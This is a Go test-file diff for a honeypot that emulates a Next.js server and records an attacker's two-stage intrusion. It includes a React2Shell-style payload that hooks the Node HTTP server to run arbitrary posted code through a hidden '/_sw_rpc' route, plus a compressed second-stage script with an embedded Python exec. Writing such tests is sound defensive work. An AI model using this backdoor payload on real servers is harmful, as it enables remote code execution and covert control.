@@ -2,6 +2,8 @@ package webtrap
 
 import (
 	"bufio"
+	"bytes"
+	"compress/flate"
 	"crypto/sha256"
 	"encoding/base64"
 	"encoding/json"
@@ -12,12 +14,14 @@ import (
 	"net/http/httptest"
 	"net/url"
 	"strings"
+	"sync/atomic"
 	"testing"
 	"time"
 
 	"github.com/tstromberg/confuSSHion/pkg/env/netlinkgpon"
 	"github.com/tstromberg/confuSSHion/pkg/env/ubuntuamd64"
 	"github.com/tstromberg/confuSSHion/pkg/holodeck"
+	"github.com/tstromberg/confuSSHion/pkg/llm"
 	"github.com/tstromberg/confuSSHion/pkg/store"
 )
 
@@ -920,5 +924,158 @@ func TestRequestAuditRecordsIncludeDateAndEmptyBodyGET(t *testing.T) {
 	}
 	if !strings.Contains(records[0].ResponseHeaders, "Date: ") || !strings.Contains(records[0].ResponseHeaders, "Content-Length: ") {
 		t.Errorf("audited ResponseHeaders missing Date or Content-Length: %q", records[0].ResponseHeaders)
+	}
+}
+
+type staticTransport func(*http.Request) (*http.Response, error)
+
+func (f staticTransport) RoundTrip(r *http.Request) (*http.Response, error) { return f(r) }
+
+func TestNextJSGraftDecompressedArtifactAndLLMFallback(t *testing.T) {
+	ctx := t.Context()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatalf("store.Open: %v", err)
+	}
+	defer st.Close() //nolint:errcheck // in-memory test DB
+
+	ubEnv, err := ubuntuamd64.New(nil, ubuntuamd64.Config{})
+	if err != nil {
+		t.Fatalf("ubuntuamd64.New: %v", err)
+	}
+
+	var llmCalls atomic.Int32
+	const simResult = "=== LAN SCAN ===\n10.0.0.1:22 SSH-2.0-OpenSSH_9.6p1\n"
+	llmClient := &llm.Client{
+		URL:   "http://llm.test/v1",
+		Model: "test-model",
+		HTTP: &http.Client{
+			Transport: staticTransport(func(_ *http.Request) (*http.Response, error) {
+				llmCalls.Add(1)
+				contentJSON, mErr := json.Marshal(map[string]string{"result": simResult})
+				if mErr != nil {
+					t.Fatalf("marshal simResult: %v", mErr)
+				}
+				payload, mErr := json.Marshal(map[string]any{
+					"choices": []map[string]any{{
+						"message": map[string]string{
+							"role":    "assistant",
+							"content": string(contentJSON),
+						},
+					}},
+				})
+				if mErr != nil {
+					t.Fatalf("marshal llm response: %v", mErr)
+				}
+				return &http.Response{
+					StatusCode: http.StatusOK,
+					Header:     http.Header{"Content-Type": {"application/json"}},
+					Body:       io.NopCloser(bytes.NewReader(payload)),
+				}, nil
+			}),
+		},
+	}
+
+	var sampledNames []string
+	var sampledJS []byte
+	deck := holodeck.New(holodeck.Config{
+		Store: st,
+		Env:   ubEnv,
+		LLM:   llmClient,
+		OnSample: func(name, _ string, _, data []byte) {
+			sampledNames = append(sampledNames, name)
+			if name == "_sw_rpc.js" {
+				sampledJS = append([]byte(nil), data...)
+			}
+		},
+	})
+	srv := &Server{Runner: deck, Port: 3000}
+
+	// Stage 1: Install /_sw_rpc graft via React2Shell.
+	install := `{"_prefix":"var _z=require('zlib');http.Server.prototype.emit=function(ev,req,res){if(req.url==='/_sw_rpc'){var _code=_z.inflateRawSync(buf).toString('utf8');Promise.resolve(Function(_code)()).then(function(o){res.end('RCE_B64:'+Buffer.from(String(o)).toString('base64'));});}};"}`
+	req := httptest.NewRequest(http.MethodPost, "/", strings.NewReader(install))
+	req.Header.Set("Next-Action", "x")
+	req.RemoteAddr = "198.51.100.77:50001"
+	srv.ServeHTTP(httptest.NewRecorder(), req)
+
+	// Stage 2: POST raw-deflated complex async IIFE containing embedded Python exec()
+	// and RegExp.exec() as application/octet-stream to /_sw_rpc.
+	jsPayload := `const pyPayload = 'exec("import os,urllib.request;print(os.uname())")';
+const bannerRe = /^SSH-2\.0-(\S+)/.exec("SSH-2.0-OpenSSH_9.6p1");
+return (async () => {
+  const out = ["=== LAN SCAN ==="];
+  // complex async scan simulated via LLM
+  return out.join("\n") + "\n";
+})();`
+	var compressed bytes.Buffer
+	zw, err := flate.NewWriter(&compressed, flate.BestCompression)
+	if err != nil {
+		t.Fatal(err)
+	}
+	_, _ = zw.Write([]byte(jsPayload)) //nolint:errcheck // bytes.Buffer
+	_ = zw.Close()                     //nolint:errcheck // bytes.Buffer
+
+	rec := httptest.NewRecorder()
+	req = httptest.NewRequest(http.MethodPost, "/_sw_rpc", bytes.NewReader(compressed.Bytes()))
+	req.Header.Set("Content-Type", "application/octet-stream")
+	req.RemoteAddr = "198.51.100.77:50002"
+	srv.ServeHTTP(rec, req)
+
+	if rec.Code != http.StatusOK {
+		t.Fatalf("POST /_sw_rpc => %d body=%q", rec.Code, rec.Body.String())
+	}
+	wantBody := "RCE_B64:" + base64.StdEncoding.EncodeToString([]byte(simResult))
+	if rec.Body.String() != wantBody {
+		t.Fatalf("POST /_sw_rpc body = %q, want %q", rec.Body.String(), wantBody)
+	}
+	if llmCalls.Load() != 1 {
+		t.Errorf("llmCalls = %d, want 1", llmCalls.Load())
+	}
+	if string(sampledJS) != jsPayload {
+		t.Errorf("OnSample _sw_rpc.js = %q, want decompressed JS (saw names %v)", sampledJS, sampledNames)
+	}
+
+	// Verify session recorded _sw_rpc.js artifact, 1 LLM call, 1 LLM fallback, and 0 bogus shell commands.
+	sessions, err := st.ListSessions(ctx, 10)
+	if err != nil {
+		t.Fatalf("ListSessions: %v", err)
+	}
+	var graftSess *store.Session
+	for _, s := range sessions {
+		if s.AuthMethod == "http/nextjs-backdoor" {
+			graftSess = s
+			break
+		}
+	}
+	if graftSess == nil {
+		t.Fatalf("missing http/nextjs-backdoor session in %+v", sessions)
+	}
+	if graftSess.LLMCalls != 1 {
+		t.Errorf("graftSess.LLMCalls = %d, want 1", graftSess.LLMCalls)
+	}
+	events, err := st.ListEvents(ctx, graftSess.SID)
+	if err != nil {
+		t.Fatalf("ListEvents: %v", err)
+	}
+	var sawJSUpload bool
+	for _, ev := range events {
+		if ev.Kind == "cmd" {
+			t.Errorf("unexpected shell command executed for complex IIFE: %q -> %q", ev.Input, ev.Output)
+		}
+		if ev.Kind == "http-upload" && strings.Contains(ev.Output, `filename="_sw_rpc.js"`) {
+			sawJSUpload = true
+		}
+	}
+	if !sawJSUpload {
+		t.Errorf("missing http-upload event for _sw_rpc.js in %+v", events)
+	}
+	fbs, err := st.ListLLMFallbacksBySession(ctx, graftSess.SID)
+	if err != nil || len(fbs) != 1 {
+		t.Fatalf("ListLLMFallbacksBySession = %d, err=%v", len(fbs), err)
+	}
+	jsSum := sha256.Sum256([]byte(jsPayload))
+	blob, err := st.GetBlob(ctx, jsSum[:])
+	if err != nil || string(blob.Data) != jsPayload {
+		t.Errorf("stored _sw_rpc.js blob = %+v, err=%v", blob, err)
 	}
 }
